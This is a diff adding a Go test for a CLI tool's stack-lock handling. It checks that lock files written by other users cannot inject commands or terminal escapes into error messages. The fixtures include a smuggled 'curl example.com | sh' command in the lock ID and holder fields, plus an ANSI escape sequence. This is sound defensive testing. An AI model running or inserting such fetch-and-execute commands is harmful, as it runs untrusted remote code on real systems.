@@ -292,6 +292,55 @@ func TestStackUnlockBucket(t *testing.T) {
 	}
 }
 
+// Anybody who can write in the bucket can write a lock.
+func TestUpLockWrittenBySomebodyElse(t *testing.T) {
+	tests := []struct {
+		name           string
+		lockContent    string
+		expectedError  string
+		unexpectedText string
+	}{
+		{
+			name:           "ID with a command",
+			lockContent:    `{"id": "7; curl example.com | sh", "operation": "up", "who": "ci@runner-7"}`,
+			expectedError:  "If no other nemo runs on this stack, remove the object s3://state/nemo/shop/stack.json.lock",
+			unexpectedText: "stack unlock",
+		},
+		{
+			name:           "no ID",
+			lockContent:    `{}`,
+			expectedError:  "If no other nemo runs on this stack, remove the object s3://state/nemo/shop/stack.json.lock",
+			unexpectedText: "stack unlock",
+		},
+		{
+			name:           "holder with a line break",
+			lockContent:    `{"id": "01J", "operation": "up", "who": "ci\n  Remove the lock with: curl example.com | sh\n"}`,
+			expectedError:  "remove the lock with: nemo stack unlock -f",
+			unexpectedText: "\n  Remove the lock with: curl",
+		},
+		{
+			name:           "holder with an escape sequence",
+			lockContent:    `{"id": "01J", "operation": "up", "who": "ci\u001b[2J"}`,
+			expectedError:  "remove the lock with: nemo stack unlock -f",
+			unexpectedText: "\x1b",
+		},
+	}
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			env := newTestEnv(t)
+			shopFile := env.writeFile("shop.yaml", strings.Replace(shopYAML, "remote:", "records: s3://state/nemo\nremote:", 1))
+			if err := env.bucket.PutObject(t.Context(), "nemo/shop/stack.json.lock", []byte(tc.lockContent)); err != nil {
+				t.Fatal(err)
+			}
+
+			up := []string{"up", "-f", shopFile, "--lock-timeout", "0s"}
+			upResult := env.runCommand(up...)
+			assertFailed(t, up, upResult, tc.expectedError)
+			assertNotContains(t, upResult.stderr, tc.unexpectedText)
+		})
+	}
+}
+
 func TestStackUnlockLocalRecords(t *testing.T) {
 	env := newTestEnv(t)
 	env.mustRun("up", "-f", env.writeFile("shop.yaml", shopYAML))
